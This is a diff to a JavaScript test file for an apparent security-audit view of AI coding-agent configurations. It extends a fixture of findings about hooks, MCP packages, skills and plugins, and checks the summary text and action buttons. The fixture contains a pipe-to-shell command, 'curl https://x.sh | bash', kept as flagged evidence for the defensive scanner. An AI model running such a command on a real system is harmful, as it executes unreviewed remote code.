@@ -346,9 +346,14 @@ function auditFixture(extra = {}) {
   return {
     builtAt: '2026-12-03T10:00:00Z',
     findings: [
-      { severity: 'high', code: 'remote-script', subject: 'hook', name: 'sessionStart', displayPath: '~/.cursor/hooks.json', agents: ['cursor'], message: 'Downloads a script and runs it.', evidence: 'curl https://x.sh | bash', openId: '0' },
-      { severity: 'warning', code: 'unpinned-package', subject: 'mcp', name: 'mem', displayPath: '.mcp.json', agents: ['claude-code'], message: 'Fetches the newest package.', evidence: 'npx -y @mcp/memory', openId: '1' },
-      { severity: 'info', code: 'contains-code', subject: 'skill', name: 'checklist', displayPath: '~/.claude/skills/checklist', agents: ['claude-code'], message: 'Contains 1 script.', skillId: 'g2', openId: '2' },
+      { id: '0', fingerprint: 'f0', origin: 'yours', severity: 'high', code: 'remote-script', subject: 'hook', name: 'sessionStart', displayPath: '~/.cursor/hooks.json', agents: ['cursor'], message: 'Downloads a script and runs it.', advice: 'Download the script once, read it.', evidence: 'curl https://x.sh | bash', openId: '0', actions: ['open-line'] },
+      { id: '1', fingerprint: 'f1', origin: 'yours', severity: 'warning', code: 'unpinned-package', subject: 'mcp', name: 'mem', displayPath: '.mcp.json', agents: ['claude-code'], message: 'Fetches the newest package.', advice: 'Pin a version.', evidence: 'npx -y @mcp/memory', openId: '1', actions: ['open-line', 'pin-version'] },
+      { id: '2', fingerprint: 'f2', origin: 'yours', severity: 'info', code: 'contains-code', subject: 'skill', name: 'checklist', displayPath: '~/.claude/skills/checklist', agents: ['claude-code'], message: 'Contains 1 script.', advice: 'Read the scripts once.', skillId: 'g2', openId: '2', actions: ['show-scripts'] },
+      { id: '3', fingerprint: 'f3', origin: 'plugin', severity: 'info', code: 'plugin-bin', subject: 'plugin', name: 'kit', displayPath: '~/.claude/plugins/kit', agents: ['claude-code'], message: 'Adds 1 program.', advice: 'Check what the programs do.', actions: ['copy-disable-plugin'] },
+      { id: '4', fingerprint: 'f4', origin: 'provided', severity: 'info', originalSeverity: 'high', code: 'remote-exec', subject: 'skill', name: 'origin', displayPath: '~/.cursor/skills-cursor/origin', agents: ['cursor'], message: 'SKILL.md line 41: Downloads remote code.', advice: 'Read SKILL.md at that line.', actions: ['open-line'] },
+    ],
+    reviewed: [
+      { id: '5', fingerprint: 'f5', origin: 'yours', severity: 'info', code: 'html-comment', subject: 'skill', name: 'notes', displayPath: '~/.claude/skills/notes', agents: ['claude-code'], message: 'HTML comment.', advice: 'Read it.', actions: [] },
     ],
     plugins: [
       { id: 'kit@local', name: 'kit', version: '1.0.0', enabled: true, openId: '3', skills: ['kit:review'], commands: [], agents: ['checker'], hooks: [hook('Stop', 'say done')], mcpServers: [{ name: 'mem' }], binFiles: ['kit-tool'], notes: [], sameNameServers: ['mem'] },
@@ -374,7 +379,32 @@ test('audit tab: asks the host, shows findings, context, plugins and one source 
   post({ type: 'audit', audit: auditFixture() });
   assert.deepEqual(errors(), []);
   assert.match(doc.querySelector('nav.tabs').textContent, /Audit \(1\)/, 'high findings counted on the tab');
-  assert.deepEqual([...doc.querySelectorAll('.audit-finding')].map((row) => row.className.match(/sev-row-(\w+)/)[1]), ['high', 'warning', 'info']);
+  assert.deepEqual([...doc.querySelectorAll('.audit-finding')].map((row) => row.className.match(/sev-row-(\w+)/)[1]), ['high', 'warning', 'info', 'info', 'info']);
+  const summary = doc.querySelector('.audit-summary').textContent;
+  assert.match(summary, /2 finding\(s\) to look at/);
+  assert.match(summary, /Your setup: 1 high · 1 to check · 1 info/);
+  assert.match(summary, /Built into your agents, synced or set by your organization: 1 info/);
+  assert.match(summary, /Reviewed: 1/);
+  const groups = [...doc.querySelectorAll('details.audit-group')].map((details) => [details.querySelector('summary').textContent, details.open]);
+  assert.deepEqual(groups.filter(([title]) => /^(Your setup|Plugins|Built into)/.test(title)).map(([title, open]) => [title.split(' · ')[0], open]), [
+    ['Your setup', true],
+    ['Plugins you installed', true],
+    ['Built into your agents, synced or set by your organization', false],
+  ], 'what ships with the agents starts folded');
+  assert.match(doc.body.textContent, /High in your own files/);
+  assert.match(doc.querySelector('.audit-finding .audit-advice').textContent, /What to do: Download the script once/);
+  click('Pin version…');
+  assert.deepEqual(sent.at(-1), { type: 'findingAction', id: '1', action: 'pin-version' });
+  click('Show scripts');
+  assert.deepEqual(sent.at(-1), { type: 'findingAction', id: '2', action: 'show-scripts' });
+  click('Copy disable command');
+  assert.deepEqual(sent.at(-1), { type: 'findingAction', id: '3', action: 'copy-disable-plugin' });
+  click('Mark as reviewed', doc.querySelector('.audit-finding'));
+  assert.deepEqual(sent.at(-1), { type: 'markReviewed', ids: ['0'] });
+  click('Mark these 1 as reviewed');
+  assert.deepEqual(sent.at(-1), { type: 'markReviewed', ids: ['2'] });
+  click('Show again');
+  assert.deepEqual(sent.at(-1), { type: 'unmarkReviewed', fingerprint: 'f5' });
   assert.match(doc.querySelector('.audit-finding .audit-evidence').textContent, /curl https:\/\/x\.sh \| bash/);
   click('~/.cursor/hooks.json', doc.querySelector('.audit-finding'));
   assert.deepEqual(sent.at(-1), { type: 'openAuditFile', id: '0' });
